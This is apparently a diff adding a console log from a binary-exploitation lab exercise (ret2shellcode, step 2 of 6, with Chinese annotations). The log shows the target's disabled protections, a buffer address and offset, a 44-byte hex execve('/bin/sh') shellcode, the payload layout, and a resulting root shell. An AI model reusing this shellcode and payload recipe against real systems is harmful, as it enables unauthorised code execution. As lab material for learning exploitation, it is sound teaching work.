@@ -1,0 +1,33 @@
+Warning: _curses.error: setupterm: could not find terminfo database
+
+Terminal features will not be available.  Consider setting TERM variable to your current terminal name (or xterm).
+
+====================================================================
+[2/6] ret2shellcode —— 自己种 shellcode，然后 ret 过去
+====================================================================
+[*] 目标二进制 : /lab/targets/ret2shellcode
+[*] 保护情况   : RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX unknown - GNU_STACK missing
+PIE:        No PIE (0x8048000)
+Stack:      Executable
+RWX:        Has RWX segments
+Stripped:   No
+[*] NX          : 关闭（可执行栈/数据段）
+[*] buf2       = 0x0804c060  (全局 .bss，非 PIE 故地址固定)
+[*] ebp - s    = 0x0000006c
+[*] shellcode 长度 = 44 字节
+[*] shellcode  = 6a68682f2f2f73682f62696e89e368010101018134247269010131c9516a045901e15189e131d26a0b58cd80
+[*] payload 长度 = 116（shellcode 用 NOP 补齐到 112，再接 &buf2）
+[x] Starting local process '/lab/targets/ret2shellcode'
+[+] Starting local process '/lab/targets/ret2shellcode': pid 137
+No system(), no /bin/sh. Plant your own shellcode!
+[*] copied to buf2
+=== PWNED ===
+uid=0(root) gid=0(root) groups=0(root)
+/lab/exp
+Debian GNU/Linux 12 \n \l
+
+
+[*] Stopped process '/lab/targets/ret2shellcode' (pid 137)
+[exit=0] exp_ret2shellcode
